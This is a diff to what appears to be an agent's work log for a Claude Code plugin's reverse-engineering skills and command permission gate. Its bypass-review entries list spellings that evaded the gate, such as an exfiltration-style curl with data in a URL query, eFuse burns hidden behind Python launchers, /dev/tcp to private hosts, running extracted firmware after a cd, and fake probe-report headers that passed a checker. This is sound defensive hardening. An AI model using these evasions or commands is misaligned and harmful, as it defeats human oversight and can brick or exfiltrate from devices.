@@ -571,3 +571,186 @@ Proof: ruff 0.17.6 clean; check-plugin ok; sync-agents --check in sync; markdown
 Open: the gate table in _cobot_nested.py still holds 2.1.311 (the next gate spec folds the diff in; until then Q1's unknown-option ask covers the 18); the eval and knowledge-refresh jobs are unproven on 2.1.331 until their next CI run; local Claude Code is 2.1.311.
 Next: the gate spec that folds in the 2.1.331 options.
 verified: tree 269c3d0c423cfa11cbe2527e284923f51c8b4b22 · ruff, check-plugin, sync-agents --check, markdownlint, option diff 2.1.311→2.1.331 (re-run after the rebase on 071b1c9)
+
+## 2026-11-24 — cobot-reverse spec: carried onto main 3e83cc6, re-checked, re-challenged
+Changed: .agent/specs/cobot-reverse.md (from 9cd29ad, written and challenged 2026-11-21; owner answers Q1–Q6: skills inside cobot, device writes ask with no grant, run and intercept sandboxed, captures outside the repo, backups kept with the keys exception, irreversible device operations never). Re-check after PRs 80–85: decision 38, the Home Assistant pointer line, the inspect readers join _cobot_secrets' set, tasks split into phase 1 (no cobot-rules edit) and phase 2 (the gate, after the F-63..F-65 PR).
+Why: the owner wants cobot-reverse before the release; the gate changed under the spec.
+Proof: layer 2–4 dry runs re-run on 3e83cc6 (still none; pipx run and uvx ask); check_probe_report loaded and run: Grade:/Acted: lines fake a pass today, so they wait for PROBE_SECTION_RE in T08; re-challenge UNSOUND (that BLOCKER), folded.
+Open: podman network create --internal egress unverified; decision number re-checked at the rebase.
+Next: phase 1 tasks T01–T05.
+verified: tree c5e727477f8a699d91327b83c538ea1283206ba4 · spec only, gate dry runs and a loaded check_probe_report
+
+## 2026-11-24 — cobot-reverse T01: the shared evidence reference
+Changed: plugins/cobot/skills/debug/references/evidence.md (R-1 confidence × authority with isolation and limitations, R-2 observations, inferences and unknowns apart, R-3 unknowns ledger, R-4 the five-line declaration, R-7 who acted, R-8 bounded negatives); debug SKILL.md step 5 grades verdicts from it; template.md gains a grade column and an Unknowns ledger; tests in tests/test_debug_skill.py.
+Why: spec cobot-reverse T01, owner-ideas-03 §1 (one evidence reference, two users).
+Proof: pytest tests/test_debug_skill.py tests/test_debug_records.py tests/test_debug_list.py 78 passed; check-plugin ok (skills 11160 chars, unchanged: a reference file is not listed); markdownlint-cli2 0.24.2 and ruff 0.17.6 clean.
+Next: T02, the reverse records check.
+verified: tree c7728c1360473764045c3f2bcd18840b51cd6874 · focused tests, check-plugin, lint
+
+## 2026-11-24 — cobot-reverse T02: reverse records, captures and backups checked
+Changed: _cobot_common.py: REVERSE_SECRET_PATTERNS (the debug list plus HTTP Basic, cookies, Wi-Fi passphrases and key-named values at any length, the <redacted> placeholder exempt), record_secret_kind over a pattern list (debug_secret_kind unchanged for the gate), reverse_capture_root and reverse_backup_root; cobot-memory: reverse list [--open] and reverse check [FILE] (record lines and excerpts, tracked captures, tracked dumps a record names, capture or backup folders others can read), and check runs it; tests/test_reverse_records.py.
+Why: spec cobot-reverse T02, story 5 (memory side); the gate's write-time deny under reverse/ is T08.
+Proof: pytest tests/test_reverse_records.py tests/test_debug_records.py tests/test_debug_list.py tests/test_cobot_memory.py all passed; ruff 0.17.6 check and format clean; cobot-memory reverse check and check exit 0 on this repository.
+Open: tracked captures are judged only once a reverse record or folder exists, so a dissector repository's test pcaps pass.
+Next: T03, expert-reverse.
+verified: tree f99d67c71ea97e807716f396dbf6cedf309c2e59 · focused tests, lint
+
+## 2026-11-24 — cobot-reverse T03: expert-reverse
+Changed: plugins/cobot/skills/expert-reverse/ (SKILL.md: the four layers, host before device, irreversible operations never run from a session, rizin never a probe's tool; references/tools.md with 19 verified and 1 reported line: versions, rz-bin, rz-hash, tshark, sigrok-cli, unblob and esptool flags, eFuse facts, the podman sandbox baseline; firmware.md, signals.md, captures.md with R-5 and R-6 and the residual); expert-homeassistant gains one pointer to the replay discipline; tests/test_reverse_skills.py.
+Why: spec cobot-reverse T03.
+Proof: pytest tests/test_reverse_skills.py tests/test_cobot_knowledge.py tests/test_check_plugin.py passed; check-plugin ok (33 skills, listed 11500 of 15000 chars); cobot-memory knowledge expert-reverse: 20 lines, 1 reported; markdownlint and ruff clean. Upstream pages read 2026-11-24 by a fetch agent: rz-bin.1 and rz-hash.1 (rizin dev), tshark 4.6 man page, sigrok.org Sigrok-cli, esptool and espefuse docs (latest), unblob.org guide.
+Open: binwalk 3 flags are reported only (the Usage wiki did not render): confirm from --help before T06 writes its guard; esptool underscore spellings unconfirmed upstream; GDB, ADB, flashrom, OpenOCD carry no version line.
+Next: T04, the /cobot:reverse lead.
+verified: tree 8f10ab8e33fe10bffa4a1ff5fcae9e4d8e8f0c4e · focused tests, check-plugin, lint
+
+## 2026-11-24 — cobot-reverse T04: the /cobot:reverse lead
+Changed: plugins/cobot/skills/reverse/SKILL.md (main thread, seven steps: frame with origin and sandbox, inspect, hypotheses, foreground investigator probes with expert-reverse, declare then run or intercept in the sandbox, device last with a read-back backup, a record checked by cobot-memory reverse check) and template.md (question, target and origin, sandbox block, folders, graded findings, declarations, device actions with backups, unknowns); a debug routing row for firmware studies; lead tests in tests/test_reverse_skills.py.
+Why: spec cobot-reverse T04.
+Proof: pytest tests/test_reverse_skills.py tests/test_debug_skill.py tests/test_check_plugin.py tests/test_workflow_skills.py passed; check-plugin ok (34 skills, listed 11903 of 15000 chars; protocol unchanged 3399); claude plugin validate plugins/cobot --strict passed; sync-agents --check in sync; markdownlint and ruff clean.
+Open: the lead names gate rows that phase 2 adds (T06–T08): until then its inspect reads ask in probes and device rows match nothing; the branch must not merge before phase 2.
+Next: T05, the docs.
+verified: tree 12d7ef272ed7739cf6f29e7c35db324ef080ed7d · focused tests, check-plugin, validate, lint
+
+## 2026-11-24 — cobot-reverse T05: decision 38 and the phase 1 docs
+Changed: decision 38 in docs/01-decisions.md (reverse as skills, four gated layers, irreversible never, the two folders, the decision 35 amendments; its enforcement column names phase 2's T06–T08); ADR-0006 amendment (cobot-reverse reserved like cobot-gcp); docs/02-design.md §3, §12 and §15; docs/architecture.md (workflow and knowledge skills, the reverse path, reverse check); docs/configuration.md (XDG_DATA_HOME backups, XDG_CACHE_HOME captures and additionalDirectories, the reverse record); README (overview, diagram, usage step 5, command table); CHANGELOG Added.
+Why: spec cobot-reverse T05; phase 1 ends here.
+Proof: full suite exit 0, coverage 98.32% (fail-under 85); markdownlint-cli2 0.24.2 clean over 154 files; check-plugin ok.
+Open: phase 2 (T06–T10) waits for the F-63..F-65 gate PR; the branch does not merge before it.
+Next: rebase on the merged gate PR, then T06.
+verified: tree 12d7ef272ed7739cf6f29e7c35db324ef080ed7d · full suite with coverage, lint, check-plugin
+
+## 2026-11-28 — cobot-reverse T06: the inspect layer for the investigator
+Changed: plugins/cobot/bin/_cobot_inspect.py (new: an allowlist per inspect tool — strings, xxd, hexdump, od, readelf, objdump, nm, rz-bin, rz-hash, binwalk, tshark, sigrok-cli; unknown options, abbreviations, response files, a second xxd operand and rz-bin URIs refused; tshark needs -r, sigrok-cli needs -i); READ_GUARDS takes one guard per tool; SCOPE_ALIASES maps an agent to its scopes, and @investigator (ALIAS_ONLY_SCOPES) matches cobot:investigator only; twelve allow rows @investigator in default.rules, written 'tool *' so nm never covers nmap; _cobot_secrets' TEXT_READERS gain the inspect readers; tests/test_reverse_gate.py (new), the investigator's corpus test is now the consultant's decisions plus the inspect tools.
+Why: spec cobot-reverse T06 (story 4, decision 36's refusal kept); rebased on main 2c98226 (PRs 86, 87) first, decision 38 still free.
+Proof: binutils 2.44 and util-linux flags checked against the installed --help; rz-bin and rz-hash man pages (rizin dev), binwalk 3 cliparser.rs, tshark(1) 4.6 and sigrok-cli(1) 0.7.2 read upstream 2026-11-28; dry runs as investigator, consultant and main thread; tests/test_reverse_gate.py, test_investigator.py, test_secret_reads_gate.py, test_cobot_rules.py and the gate differential pass; ruff clean.
+Open: tshark -z left out (its full list unread); binwalk 3 flags from source, not a --help run; no inspect tool beyond binutils installed locally.
+Next: T07, the run, intercept, device and irreversible rows.
+verified: tree 7c9f23f59d9b4d51fec59aaf9d22fdf6cd5da770 · inspect dry runs, focused gate tests, ruff
+
+## 2026-11-28 — cobot-reverse T07: the run, intercept, device and irreversible layers
+Changed: plugins/cobot/bin/_cobot_reverse.py (new: device steps ask in every spelling — esptool and esptool.py, python* -m, pipx run, uvx; adb but devices and version; fastboot, flashrom, dfu-util, avrdude, openocd, st-flash, pyocd, probe-rs, stm32flash, minipro, mosquitto_pub; pio -t upload, idf.py flash and monitor, arduino-cli upload, esphome upload and run; dd of=/dev/*; serial tools on /dev/tty*; nc, telnet, socat to a private or .local host; curl and wget bodies, uploads and writing methods to one; --device and keep-groups on a sandbox run. Irreversible never: espefuse but summary and dump, espsecure, esptool write_mem, fastboot oem and flashing lock, idf.py efuse- writes. Target code under a capture, backup or extraction folder, a script there, chmod +x on one. podman exec asks however deep the runner chain. The sandbox ask names --privileged, host namespaces, --cap-add, weak security-opts, --userns=host or keep-id, a / or home or socket mount); cobot-rules calls it per segment with the program word as written (program_path) and no allow answers it; podman's global options from 5.4.2 --help; QEMU_, WIRESHARK_, RZ_ prefixes and SIGROKDECODE_DIR as start variables; 34 ask rows in default.rules (podman and VM spellings, qemu-*, frida*, analyzeHeadless, unblob, binwalk, tshark, dumpcap, tcpdump, mitm*, nmap, sigrok-cli); tests/test_reverse_gate.py T07 section.
+Why: spec cobot-reverse T07 (stories 2 and 3, answers 2, 3 and 6); built on F-63 (gdb, gdbserver and frida are opaque, no second row) and F-65 (start variables, QEMU_ added).
+Proof: every Trust boundaries spelling dry-run on the main thread and under sh -c; the staged tree's test_reverse_gate, test_investigator, test_cobot_rules, test_gate_f63_f65, test_gate_differential and test_secret_reads_gate pass; grant esptool exits 2.
+Open: podman network create --internal egress under rootless netavark still unverified (the row asks either way); mosquitto_sub and esphome logs left silent.
+Next: T08, the report lines, the WebFetch gate and the reverse record deny.
+verified: tree 1b83ed0d5638dbf3300c42bd9c85b982d807f317 · T07 dry runs, focused gate tests on the staged tree, ruff
+
+## 2026-11-28 — cobot-reverse T08: graded probe reports, the WebFetch gate, reverse records refused secrets
+Changed: PROBE_SECTION_RE knows Grade: and Acted:, so neither counts as a Needs: item nor carries a proof; the investigator's report gains both lines, its description names /cobot:reverse, its read list names the inspect tools (sync-agents wrote the agy twin); hooks.json's PreToolUse matcher gains WebFetch, judge() routes WebFetch to WebFetch(<url glob>) rows (judge_webfetch), ask WebFetch(*) @investigator in default.rules, and the debug skill's lead fetches advisory pages itself; record_secret replaces debug_record_secret over RECORD_FOLDERS (debug with DEBUG_SECRET_PATTERNS, reverse with REVERSE_SECRET_PATTERNS); tests in test_probe_report.py and test_reverse_gate.py.
+Why: spec cobot-reverse T08 (stories 5, 6 and 7; decision 35 amended).
+Proof: full suite with coverage exit 0, 98.37 % (fail-under 85); ruff clean; check-plugin ok (agents ≈ 626 tokens); sync-agents --check in sync; the hook payload end to end asks for a probe's WebFetch.
+Open: debug-routes-by-evidence and debug-read-only (paid) not re-run here: no network; CI on the PR.
+Next: T09, the two evals.
+verified: tree 62df09c2438137cc8efa094a3efae1fc9611675b · full suite with coverage, ruff, check-plugin, sync-agents --check
+
+## 2026-11-28 — cobot-reverse T09: evals reverse-inspect-first and reverse-device-declared
+Changed: plugins/cobot/evals/reverse-inspect-first (a firmware-shaped blob naming a broker and topics; graders: investigator called with expert-reverse, no extraction, emulation, chmod +x or container, the broker named, a grade, no execution claimed, a record under .agent/reverse/, no question) and reverse-device-declared (the owner's own image, no device attached; graders: a declaration with its failure signal and stop condition, read-flash then sha256 then write-flash, the backup under cobot/reverse/…/backups, no device command run, no eFuse burn or --encrypt, a record, no question). Prompts open on a bare /cobot:reverse line; fixtures hold no value that authenticates (x).
+Why: spec cobot-reverse T09 (stories 1 and 2).
+Proof: tests/test_eval_graders.py -k reverse passes (patterns compile, fixtures run clean in an empty folder); both fixtures run by hand, strings on the blobs show only the seeded text; shellcheck clean.
+Open: no local paid eval run (no network in this session): CI -f cases=reverse-* on the PR is the first.
+Next: T10, the phase 2 docs.
+verified: tree 456601c32b8f6e800ddd31fcc358ac4a0172167e · eval grader checks, fixtures in empty folders, shellcheck
+
+## 2026-11-28 — cobot-reverse T10: the phase 2 docs
+Changed: docs/configuration.md gains a Reverse engineering section (the four layers as gated, the WebFetch rows, the reverse record deny) and the cloud read lists name the @investigator rows; decision 38's enforcement column names what phase 2 built; README Security states the study's residual (probe transcripts, a pattern list, git add ., parser bugs); CHANGELOG Security entry; the spec's Converge section records T06–T10 and what stays unverified.
+Why: spec cobot-reverse T10; the branch is complete.
+Proof: markdownlint-cli2 0.24.2 0 issues over 154 files; check-plugin ok; the full suite with coverage (98.37 %) ran on the T08 code.
+Open: podman network create --internal egress under rootless netavark, binwalk 3 flags against a --help run, the paid evals (CI on the PR).
+Next: the owner's go for the push and the PR.
+verified: tree 456601c32b8f6e800ddd31fcc358ac4a0172167e · markdownlint, check-plugin, full suite with coverage
+
+## 2026-11-28 — cobot-reverse bypass fix A: irreversible operations behind launchers
+Changed: _cobot_reverse.device_argv reads every Espressif name in a launcher line and takes the strictest (espsecure, espefuse, esptool), so a --from or --spec value never hides the tool that runs; espressif_name reads -mespefuse, espefuse.__main__, espefuse.py and paths; pio and platformio (pkg exec) join the launchers, py and pypy the Python names; fastboot locks are read in any case and oem relock joins them; idf.py reads efuse_ spellings as efuse-.
+Why: bypass review of T06–T08 (independent agent on the 2c98226..HEAD gate diff, 2026-11-28): BLOCKERs python3 -mespefuse, -m espefuse.__main__ and pio pkg exec -- espefuse.py had no decision; MAJOR uvx --from esptool espefuse burn-efuse only asked; MINORs py/pypy3, fastboot OEM LOCK and relock, idf.py efuse_burn.
+Proof: each finding a deny row (twelve) or ask row (four) in tests/test_reverse_gate.py; the file passes; ruff clean.
+Open: the review's other findings, one fix per commit.
+Next: fix B, device nodes and private hosts.
+verified: tree 22352e2b06473646d845311d9fae50ade49ccbd3 · tests/test_reverse_gate.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix B: device nodes, device sockets and private-host spellings
+Changed: _cobot_reverse: a serial port, block device, USB or HID node in any program's words is a device step (ls, stat, readlink, realpath, udevadm, test, file and lsblk only name it), so tee, cp, pv, miniterm and the inspect tools on a port ask; redirect_reason, called from judge_bash over every redirection target, asks for > /dev/ttyUSB0 and bash's /dev/tcp or /dev/udp to a private host; private_host reads inet_aton forms (3232235785, 0xc0a80109, 192.168.265), bare IPv6, a zone id and a trailing dot, and never a bare number (0.0.0.0/8); a sandbox run's option values are read in every form (-v/:/h, //, --group-add=keep-groups), a /dev mount is a device step, label:disable and systempaths=unconfined are weakening, and the run verb is found past global options.
+Why: bypass review 2026-11-28: MAJORs redirections and tee/cp to a port or disk, miniterm, inet_aton and IPv6 spellings, /dev/tcp, keep-groups= and /dev mounts (all none); MINORs the inspect tools on /dev nodes, the hostile-flag spellings and the container --log-level verb parse.
+Proof: each finding an ask row or a named-flag row in tests/test_reverse_gate.py, the silent neighbours too (ls /dev/ttyUSB*, a public /dev/tcp, -m 30, > /dev/null); test_reverse_gate.py and test_investigator.py pass; ruff clean.
+Open: the review's remaining findings.
+Next: fix C, target code.
+verified: tree c4834f1ec65848aa4e34dc9196cb555539950fdc · tests/test_reverse_gate.py, tests/test_investigator.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix C: target code after a cd, through any interpreter, under find and chmod -R
+Changed: cobot-rules' cd_targets reads every cd and pushd target of a command as written (the walk follows only existing folders, and a fresh extraction is not on disk), and judge_bash hands them with the segment's folders to the reverse layer; _cobot_reverse.under_root reads a relative path from each of those folders, and with whole=True a path naming the folder itself; SCRIPT_RUNNER_RE takes the shells, Python, Perl, Node, Lua, Ruby, PHP, Deno, Bun and Tcl; find with -exec, -execdir, -ok or -okdir over a root asks; chmod reads each clause of a comma mode; EXTRACTION_RE reads squashfs-root-0 and its kin.
+Why: bypass review 2026-11-28: MAJORs cd squashfs-root && ./bin/busybox (and pushd, subshells, a cache root), python3/perl/node/lua on a script in a root, find squashfs-root -exec {}, chmod -R +x on the folder, comma modes; MINOR squashfs-root-0.
+Proof: each finding an ask row, reads inside a root and programs outside one silent rows, in tests/test_reverse_gate.py; it, test_cobot_rules.py and test_gate_f57.py pass; ruff clean.
+Open: order and subshells of cd are not read (an over-read, stricter only).
+Next: fix D, sandbox spellings.
+verified: tree 6f86c789ab6542da6709ca651f9bb9dc184f9450 · tests/test_reverse_gate.py, tests/test_cobot_rules.py, tests/test_gate_f57.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix D: every container and root-filesystem spelling asks
+Changed: default.rules asks podman restart, attach (both container forms), pod start and restart, podman compose, podman-compose, docker container run and create, docker compose up and run, nerdctl, systemd-nspawn, proot, runc and crun; buildah's global options (buildah(1)) join GLOBAL_OPTIONS so buildah --storage-driver vfs run meets its row.
+Why: bypass review 2026-11-28, MAJOR: these started or entered a container with no decision, against the trust table's every podman and VM spelling.
+Proof: each spelling an ask row in tests/test_reverse_gate.py (podman ps, buildah images, docker compose ps stay silent by dry run); the file passes.
+Open: none for this class.
+Next: fix E, the reverse record patterns.
+verified: tree f2fa376ccc42e88822894fc2740ae17ff052da51 · tests/test_reverse_gate.py
+
+## 2026-11-28 — cobot-reverse bypass fix E: reverse record patterns read prefixed and quoted names
+Changed: _cobot_common's REVERSE_SECRET_PATTERNS: a key name starts after any non-alphanumeric (mqtt_password, wpa_psk; \b failed after _), may carry a suffix (secret_key) and a JSON quote before its colon, _pass and _pw count as a suffix only; the cookie and Wi-Fi patterns read the same way. One list serves the gate's write-time deny and cobot-memory reverse check.
+Why: bypass review 2026-11-28, MAJOR: mqtt_password: ab, "password": "<v>", {"psk":"<v>"}, wpa_psk=, mqtt_pass: and a JSON cookie passed at short length, against story 5's any length.
+Proof: each finding a named-kind row in tests/test_reverse_records.py and a deny row in tests/test_reverse_gate.py, values built at run time; redacted and prose lines (tests pass: 12, passive: yes, bypass: none) stay clean; test_reverse_records, test_debug_records, test_cobot_memory and test_reverse_gate pass; ruff clean.
+Open: a name with a suffix reads wider (tokens: 5 would be refused in a reverse record).
+Next: fix F, the probe report headers.
+verified: tree 406bce1430403d2fbafc7e955c7f45ac7593c8d2 · reverse and debug record tests, test_cobot_memory, test_reverse_gate, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix F: probe report headers in any markdown form
+Changed: PROBE_SECTION_RE reads a section header in any case, after list marks, numbers, quotes or a heading, in bold or code, with a parenthesis or a space before the colon, a full-width colon, or as a heading with no colon; PROBE_SECTIONS names them once.
+Why: bypass review 2026-11-28, MAJOR: **Grade:** `cmd` exit 0 (and grade:, Grade :, > Grade:, 1. Grade:, ### Grade, Grade (…):, + Acted:, NBSP and full-width colons) left the proof inside Checks:, so a fake passed check_probe_report; the old regex matched none of the eleven forms (checked).
+Proof: the eleven forms are fail rows in tests/test_probe_report.py (37 pass); the report tests of test_cobot_rules pass; ruff clean.
+Open: the same widening applies to every probe header (stricter only).
+Next: fix G, the investigator's curl.
+verified: tree 145115004f62f969aff727b9627465b4f1594ede · tests/test_probe_report.py, test_cobot_rules -k report, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix G: the investigator's curl and wget ask
+Changed: _cobot_reverse.probe_fetch asks for curl and wget as cobot:investigator in every form (a glob in the URL, sh -c, a path), called per segment from judge_bash; the consultant's and the auditor's curl -s rows are unchanged; the investigator's corpus test admits the fetchers beside the inspect tools; a comment in default.rules points at the check. A row was tried first and dropped: a ? in the URL makes the segment holed, and the holed path never met the prompt-only row.
+Why: bypass review 2026-11-28, BLOCKER: curl -s https://<host>/?d=<plaintext> was silent for the probe through the consultant's read list, past story 6's WebFetch gate; MAJOR: curl -s GET to a device acted (Tasmota cmnd=Reset). Decision 35 amended again: a probe's fetch asks; the debug lead already fetches (debug step 2).
+Proof: six ask rows (and the consultant unchanged) in tests/test_reverse_gate.py; test_reverse_gate, test_investigator and test_secret_reads_gate pass; ruff clean.
+Open: gh api repos/* GETs stay silent for every read-only agent (their path can carry text; GitHub only).
+Next: fix H, other device reaches, then the docs.
+verified: tree 434112e61576d513343dd9eba0f05a0989607235 · tests/test_reverse_gate.py, tests/test_investigator.py, tests/test_secret_reads_gate.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix H: OTA, TFTP, CoAP and httpie writes to a device
+Changed: _cobot_reverse: espota and espota.py are device tools, found behind python3 too (device_argv reads any device tool after a launcher); tftp and coap-client join the raw tools (any connection to a private host asks); httpie (http, https, xh) asks for a method word, --form or a key=value, key:=json or key@file item sent to a private host.
+Why: bypass review 2026-11-28, MINOR: espota.py -i <ip> -f fw, tftp put, coap-client -m put and http POST to a device had no decision.
+Proof: eight ask rows and three silent rows (an httpie read of a device, httpie and CoAP to a public host) in tests/test_reverse_gate.py; the file passes; ruff clean.
+Open: scp and rsync to a private host, mosquitto_sub and esphome logs: owner questions (not in the spec; no decision taken).
+Next: the docs, then the full suite.
+verified: tree 8cb5c57320da71004b3335186e8855282c790211 · tests/test_reverse_gate.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass follow-up: two regressions the full suite caught
+Changed: the docker compose up and run rows of fix D are dropped (the corpus keeps docker compose up -d silent, a tested default; docker compose run was already judged as a runner); cd targets and under_root expand ~ with os.path.expanduser, which leaves ~someone as written where Path.expanduser raised (cd ~someone && make test lost its ask); a silent row each for docker compose up -d and chmod +x ~nosuchuser/x.
+Why: the full suite after fixes A–H failed test_decide_defaultRules_returnsExpectedDecision[docker compose up -d] and test_runner_afterCd_resolvedFromTheDirectoryInEffect[cd ~someone && make test] (coverage 98.36 %, everything else passed).
+Proof: both tests and tests/test_reverse_gate.py pass; ruff clean.
+Open: the docs and the review verdict, then the owner's Q7 answer.
+Next: the docs commit.
+verified: tree b791670f1aefb903a985f3fb98ef5bc46090565b · the two failing tests, tests/test_reverse_gate.py, ruff
+
+## 2026-11-28 — cobot-reverse bypass review: verdict and docs
+Changed: the spec's Converge records the bypass review and Q7; docs/configuration.md's Reverse engineering section names what fixes A–H closed (launchers, device nodes and /dev/tcp, private-host spellings, target code after a cd and through any interpreter, the container spellings, the probe's curl and wget, the header forms, the prefixed and quoted record names); decision 38 amends decision 35 for curl and wget; CHANGELOG Security entry.
+Why: bypass review of T06–T08 by an independent agent (the 2c98226..HEAD gate diff and the spec, not the build's conclusions), 2026-11-28. Verdict: 4 BLOCKER, 12 MAJOR, 8 MINOR; folded in eight commits plus one regression follow-up, each finding a test row; WebSearch not folded (the investigator has no such tool); mosquitto_sub, esphome logs and scp/rsync to a device put to the owner as Q7.
+Proof: markdownlint-cli2 0.24.2 0 issues; the full suite before the follow-up: everything but the two regressions passed, coverage 98.36 %.
+Open: Q7.
+Next: the owner's answer to Q7, then the full suite.
+verified: tree b791670f1aefb903a985f3fb98ef5bc46090565b · markdownlint, the full suite (two regressions fixed in the commit before)
+
+## 2026-11-28 — cobot-reverse Q7: mosquitto_sub and esphome logs ask, for the owner
+Changed: _cobot_reverse: mosquitto_sub and mosquitto_rr join the device tools, esphome logs joins esphome's device words, and a launcher line reads any device tool (python3 -m esphome logs, pipx run esphome logs); the spec's trust table and Q7 hold the answer; docs/configuration.md's device list and CHANGELOG Security name them.
+Why: the owner, relayed verbatim, 2026-11-28: "Ask on both" (mosquitto_sub and esphome logs, put as Q7 after the bypass review). mosquitto_rr publishes a request as mosquitto_pub does, so it asks with them. scp and rsync to a private host are not named by the answer: silent and open.
+Proof: nine ask rows (paths, options, python -m, -mesphome, pipx run), each with five owner allows that must not answer it, and two silent rows (esphome config, compile) in tests/test_reverse_gate.py; the file passes; ruff and markdownlint clean.
+Open: scp and rsync to a private host.
+Next: the full suite and the checks, then the owner's go for the push.
+verified: tree fd5f107bf19f278207ff61bc939d06034aa3198f · tests/test_reverse_gate.py, ruff, markdownlint
+
+## 2026-11-28 — cobot-reverse Q8: scp and rsync with a device ask, for the owner
+Changed: _cobot_reverse.copies_with_device: scp and rsync ask as device steps when a remote operand (user@host:path, host:path, [v6]:path, host::module, rsync://) or a jump host (-J, -Jhost, -o ProxyJump=, -oProxyJump=) names a private host (private_host: numeric, IPv6, .local), in any position; local copies and copies to a public host are unchanged; the spec's trust table and Q8, docs/configuration.md and CHANGELOG Security record it.
+Why: the owner, relayed verbatim, 2026-11-28: "Ask on both" (scp and rsync to or from a device). F-72 (rsync -e, RSYNC_RSH) stays its own finding.
+Proof: 20 spellings (sh -c included) each ask under four owner allows (*, scp*, rsync*, a literal match), five local or public copies silent, in tests/test_reverse_gate.py; it and test_cobot_rules.py pass; ruff and markdownlint clean.
+Open: F-72.
+Next: the full suite, the checks and the PR body.
+verified: tree c84e93ead5e4210fcc81ffaf16852ef663d550ae · tests/test_reverse_gate.py, tests/test_cobot_rules.py, ruff, markdownlint
